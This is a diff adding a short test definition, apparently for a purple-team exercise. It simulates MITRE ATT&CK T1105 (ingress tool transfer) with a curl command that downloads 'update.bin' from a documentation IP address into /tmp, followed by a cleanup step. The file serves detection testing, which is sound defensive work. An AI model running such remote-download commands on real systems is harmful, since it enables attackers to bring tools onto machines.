@@ -1,0 +1,7 @@
+id: P08
+name: File download with curl to a temporary directory
+attack: T1105
+user: alice
+# 203.0.113.10 is a documentation address: the request never reaches anything
+run: curl -s -m 3 -o /tmp/purple-dl http://203.0.113.10:8443/update.bin || true
+cleanup: rm -f /tmp/purple-dl
